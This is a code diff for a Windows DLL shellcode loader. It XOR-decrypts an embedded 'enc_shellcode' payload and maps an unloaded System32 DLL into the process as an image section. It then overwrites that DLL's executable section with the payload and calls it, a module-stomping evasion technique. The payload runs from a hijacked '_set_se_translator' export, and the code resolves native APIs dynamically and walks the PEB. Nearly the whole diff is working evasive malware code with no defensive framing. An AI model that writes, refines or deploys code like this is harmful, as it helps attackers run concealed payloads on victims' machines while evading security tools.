@@ -31,8 +31,24 @@ typedef struct _MY_PEB {
     MY_PEB_LDR_DATA *Ldr;
 } MY_PEB;
 
+#define NT_SUCCESS(Status) (((NTSTATUS)(Status)) >= 0)
+#define SEC_IMAGE 0x1000000
+
+typedef NTSTATUS (NTAPI *pNtCreateSection)(PHANDLE, ACCESS_MASK, PVOID, PLARGE_INTEGER, ULONG, ULONG, HANDLE);
+typedef NTSTATUS (NTAPI *pNtMapViewOfSection)(HANDLE, HANDLE, PVOID*, ULONG_PTR, SIZE_T, PLARGE_INTEGER, PSIZE_T, DWORD, ULONG, ULONG);
+typedef NTSTATUS (NTAPI *pNtProtectVirtualMemory)(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+typedef HANDLE (WINAPI *pFindFirstFileW)(LPCWSTR, LPWIN32_FIND_DATAW);
+typedef BOOL (WINAPI *pFindNextFileW)(HANDLE, LPWIN32_FIND_DATAW);
+typedef BOOL (WINAPI *pFindClose)(HANDLE);
+typedef UINT (WINAPI *pGetSystemDirectoryW)(LPWSTR, UINT);
+typedef HANDLE (WINAPI *pCreateFileW)(LPCWSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
+typedef BOOL (WINAPI *pCloseHandle)(HANDLE);
+typedef HANDLE (WINAPI *pGetCurrentProcess)(void);
+
 extern unsigned char _binary_enc_shellcode_bin_start[];
 extern unsigned char _binary_enc_shellcode_bin_end[];
+
+void ___chkstk_ms(void) { return; }
 
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved)
 {
@@ -157,24 +173,39 @@ static int is_excluded(const char *name)
     return 0;
 }
 
-typedef struct _PEB_LDR_DATA2 {
-    BYTE Reserved1[8];
-    PVOID Reserved2[3];
-    LIST_ENTRY InMemoryOrderModuleList;
-} PEB_LDR_DATA2;
-
-typedef struct _LDR_DATA_TABLE_ENTRY2 {
-    LIST_ENTRY InLoadOrderLinks;
-    LIST_ENTRY InMemoryOrderLinks;
-    LIST_ENTRY InInitializationOrderLinks;
-    PVOID DllBase;
-    PVOID EntryPoint;
-    ULONG SizeOfImage;
-    MY_UNICODE_STRING FullDllName;
-    MY_UNICODE_STRING BaseDllName;
-} LDR_DATA_TABLE_ENTRY2;
-
 static int triggered = 0;
+
+static int is_dll_loaded(const WCHAR *name, MY_PEB *peb)
+{
+    MY_PEB_LDR_DATA *ldr = peb->Ldr;
+    LIST_ENTRY *head = &ldr->InMemoryOrderModuleList;
+    LIST_ENTRY *entry = head->Flink;
+    while (entry != head) {
+        MY_LDR_DATA_TABLE_ENTRY *mod = (MY_LDR_DATA_TABLE_ENTRY *)((BYTE *)entry - sizeof(LIST_ENTRY));
+        if (mod->BaseDllName.Buffer && mod->BaseDllName.Length > 0) {
+            WCHAR *a = mod->BaseDllName.Buffer;
+            const WCHAR *b = name;
+            int match = 1;
+            while (*a && *b) {
+                WCHAR ca = *a, cb = *b;
+                if (ca >= 'A' && ca <= 'Z') ca += 32;
+                if (cb >= 'A' && cb <= 'Z') cb += 32;
+                if (ca != cb) { match = 0; break; }
+                a++; b++;
+            }
+            if (match && *a == 0 && *b == 0) return 1;
+        }
+        entry = entry->Flink;
+    }
+    return 0;
+}
+
+static int is_excluded_w(const WCHAR *name)
+{
+    char ascii[256];
+    w2l_a(name, ascii, 256);
+    return is_excluded(ascii);
+}
 
 void *_set_se_translator(void *translator)
 {
@@ -192,56 +223,104 @@ void *_set_se_translator(void *translator)
     for (i = 0; i < sc_len; i++)
         dec_buf[i] = enc_sc[i] ^ xor_key[i % xor_key_len];
 
-    MY_PEB *peb;
-    peb = (MY_PEB *)__readgsqword(0x60);
+    HMODULE hNtdll = LoadLibraryA("ntdll.dll");
+    HMODULE hK32 = LoadLibraryA("kernel32.dll");
+    pNtCreateSection fNtCreateSection = (pNtCreateSection)GetProcAddress(hNtdll, "NtCreateSection");
+    pNtMapViewOfSection fNtMapViewOfSection = (pNtMapViewOfSection)GetProcAddress(hNtdll, "NtMapViewOfSection");
+    pNtProtectVirtualMemory fNtProtectVirtualMemory = (pNtProtectVirtualMemory)GetProcAddress(hNtdll, "NtProtectVirtualMemory");
+    pFindFirstFileW fFindFirstFileW = (pFindFirstFileW)GetProcAddress(hK32, "FindFirstFileW");
+    pFindNextFileW fFindNextFileW = (pFindNextFileW)GetProcAddress(hK32, "FindNextFileW");
+    pFindClose fFindClose = (pFindClose)GetProcAddress(hK32, "FindClose");
+    pGetSystemDirectoryW fGetSystemDirectoryW = (pGetSystemDirectoryW)GetProcAddress(hK32, "GetSystemDirectoryW");
+    pCreateFileW fCreateFileW = (pCreateFileW)GetProcAddress(hK32, "CreateFileW");
+    pCloseHandle fCloseHandle = (pCloseHandle)GetProcAddress(hK32, "CloseHandle");
+    pGetCurrentProcess fGetCurrentProcess = (pGetCurrentProcess)GetProcAddress(hK32, "GetCurrentProcess");
 
-    MY_PEB_LDR_DATA *ldr = peb->Ldr;
-    LIST_ENTRY *head = &ldr->InMemoryOrderModuleList;
-    LIST_ENTRY *entry = head->Flink;
+    MY_PEB *peb = (MY_PEB *)__readgsqword(0x60);
 
-    while (entry != head) {
-        MY_LDR_DATA_TABLE_ENTRY *mod = (MY_LDR_DATA_TABLE_ENTRY *)((BYTE *)entry - sizeof(LIST_ENTRY));
+    WCHAR sys_dir[MAX_PATH];
+    fGetSystemDirectoryW(sys_dir, MAX_PATH);
 
-        if (mod->DllBase && mod->BaseDllName.Buffer && mod->BaseDllName.Length > 0) {
-            char name_ascii[256];
-            w2l_a(mod->BaseDllName.Buffer, name_ascii, 256);
+    WCHAR search_path[MAX_PATH];
+    int si = 0;
+    while (sys_dir[si]) { search_path[si] = sys_dir[si]; si++; }
+    search_path[si++] = '\\'; search_path[si++] = '*'; search_path[si++] = '.';
+    search_path[si++] = 'd'; search_path[si++] = 'l'; search_path[si++] = 'l'; search_path[si] = 0;
 
-            if (!is_excluded(name_ascii)) {
-                unsigned char *base = (unsigned char *)mod->DllBase;
-                IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)base;
+    WIN32_FIND_DATAW wfd;
+    HANDLE hFind = fFindFirstFileW(search_path, &wfd);
+    if (hFind == INVALID_HANDLE_VALUE) {
+        memset(dec_buf, 0, sc_len);
+        return (void *)0;
+    }
 
-                if (dos->e_magic == 0x5A4D) {
-                    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)(base + dos->e_lfanew);
-                    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
-                    int j;
+    do {
+        if (is_excluded_w(wfd.cFileName) || is_dll_loaded(wfd.cFileName, peb))
+            continue;
 
-                    for (j = 0; j < nt->FileHeader.NumberOfSections; j++) {
-                        if (sec[j].Characteristics & IMAGE_SCN_MEM_EXECUTE) {
-                            DWORD sec_size = sec[j].Misc.VirtualSize;
+        WCHAR full_path[MAX_PATH];
+        int pi = 0;
+        while (sys_dir[pi]) { full_path[pi] = sys_dir[pi]; pi++; }
+        full_path[pi++] = '\\';
+        int fi = 0;
+        while (wfd.cFileName[fi]) { full_path[pi++] = wfd.cFileName[fi++]; }
+        full_path[pi] = 0;
 
-                            if (sec_size >= sc_len) {
-                                unsigned char *target = base + sec[j].VirtualAddress;
-                                DWORD old_protect;
+        HANDLE hFile = fCreateFileW(full_path, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+        if (hFile == INVALID_HANDLE_VALUE)
+            continue;
 
-                                VirtualProtect(target, sc_len, PAGE_READWRITE, &old_protect);
-                                memcpy(target, dec_buf, sc_len);
-                                VirtualProtect(target, sc_len, old_protect, &old_protect);
+        HANDLE hSection = NULL;
+        NTSTATUS status = fNtCreateSection(&hSection, SECTION_ALL_ACCESS, NULL, NULL, PAGE_READONLY, SEC_IMAGE, hFile);
+        fCloseHandle(hFile);
 
-                                memset(dec_buf, 0, sc_len);
+        if (!NT_SUCCESS(status))
+            continue;
 
-                                void (*exec)(void) = (void (*)(void))target;
-                                exec();
+        PVOID base_addr = NULL;
+        SIZE_T view_size = 0;
+        status = fNtMapViewOfSection(hSection, fGetCurrentProcess(), &base_addr, 0, 0, NULL, &view_size, 1, 0, PAGE_READWRITE);
+        fCloseHandle(hSection);
 
-                                return (void *)0;
-                            }
-                        }
-                    }
+        if (!NT_SUCCESS(status))
+            continue;
+
+        unsigned char *base = (unsigned char *)base_addr;
+        IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)base;
+        if (dos->e_magic != 0x5A4D)
+            continue;
+
+        IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)(base + dos->e_lfanew);
+        IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+        int j;
+
+        for (j = 0; j < nt->FileHeader.NumberOfSections; j++) {
+            if (sec[j].Characteristics & IMAGE_SCN_MEM_EXECUTE) {
+                DWORD sec_size = sec[j].Misc.VirtualSize;
+
+                if (sec_size >= sc_len) {
+                    unsigned char *target = base + sec[j].VirtualAddress;
+                    PVOID protect_addr = (PVOID)target;
+                    SIZE_T protect_size = (SIZE_T)sc_len;
+                    ULONG old_protect = 0;
+
+                    fNtProtectVirtualMemory(fGetCurrentProcess(), &protect_addr, &protect_size, PAGE_READWRITE, &old_protect);
+                    memcpy(target, dec_buf, sc_len);
+                    fNtProtectVirtualMemory(fGetCurrentProcess(), &protect_addr, &protect_size, PAGE_EXECUTE_READ, &old_protect);
+
+                    memset(dec_buf, 0, sc_len);
+                    fFindClose(hFind);
+
+                    void (*exec)(void) = (void (*)(void))target;
+                    exec();
+
+                    return (void *)0;
                 }
             }
         }
-        entry = entry->Flink;
-    }
+    } while (fFindNextFileW(hFind, &wfd));
 
+    fFindClose(hFind);
     memset(dec_buf, 0, sc_len);
     return (void *)0;
 }
